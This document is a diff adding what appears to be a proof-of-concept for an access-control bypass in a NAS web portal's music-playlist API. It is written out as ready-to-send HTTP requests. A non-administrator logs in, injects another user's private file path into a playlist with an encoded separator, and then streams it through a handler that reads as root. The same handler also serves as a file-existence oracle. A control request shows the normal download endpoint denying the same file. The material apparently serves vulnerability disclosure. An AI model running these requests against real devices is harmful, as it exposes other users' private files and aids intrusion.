@@ -1,0 +1,65 @@
+[Step 1] Log in as any non-administrator NAS account. The response contains the
+session id ("sid") and "isadministrators": false.
+
+POST /portal/apis/login.cgi HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 51
+Connection: close
+
+act=login&account=user1&password=Passw0rd%21&stay=1
+
+[Step 2] Add a file from another user's home directory to the caller's personal
+music playlist. The trailing ",:?" is the playlist entry separator used by the
+handler (URL-encoded as %2C%3A%3F). The response is a success even though the
+path belongs to a share the account cannot access.
+
+POST /portal/apis/fileExplorer/music.cgi?sid=<sid from Step 1> HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 64
+Connection: close
+
+act=add&idx=0&file=/volume1/home/admin/private_song.mp3%2C%3A%3F
+
+[Step 3] Request live playback. The handler stats the stored path as root; for the
+protected file the response carries audio headers and, when the App Central
+ffmpeg package used by the music feature is installed, the transcoded audio
+stream. A nonexistent path returns error 5611 instead, which turns the handler
+into a file-existence oracle for the whole NAS filesystem.
+
+POST /portal/apis/fileExplorer/music.cgi?sid=<sid from Step 1> HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 31
+Connection: close
+
+act=live&idx=1&sec=0&transfer=1
+
+Expected response for an existing protected file (headers only when ffmpeg is
+not installed; the audio stream follows the headers when it is):
+
+HTTP/1.1 200 OK
+Connection: keep-alive
+Keep-Alive: timeout=20
+Content-Type: audio/mpeg
+Content-Length: <derived from the stored file>
+
+Expected response for a nonexistent path:
+
+{ "success": false, "error_code": 5611, "error_msg": "file not exist" }
+
+[Control] The regular download endpoint enforces the share ACL and refuses the
+same protected file with error 5025, while the music handler above accepts it.
+
+POST /portal/apis/fileExplorer/download.cgi?sid=<sid from Step 1> HTTP/1.1
+Host: <target>:8000
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 51
+Connection: close
+
+act=download&path=/private&total=1&file=secret2.mp3
+
+Expected control response:
+
+{ "success": false, "error_code": 5025, "lacked_acl": 1, "error_msg": "Permission denied (-13)" }
